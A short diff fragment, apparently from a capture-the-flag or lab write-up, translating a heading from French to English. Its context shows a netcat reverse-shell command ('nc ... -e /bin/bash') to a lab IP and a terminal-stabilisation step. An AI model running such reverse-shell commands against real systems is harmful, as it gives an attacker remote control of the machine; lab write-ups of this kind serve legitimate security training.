@@ -138,7 +138,7 @@ nc 10.10.14.26 443 -e /bin/bash
 
 <figure><img src="../../../.gitbook/assets/image (2656).png" alt=""><figcaption></figcaption></figure>
 
-#### Traitement du terminal
+#### Terminal Handling
 
 ```bash
 script /dev/null -c bash
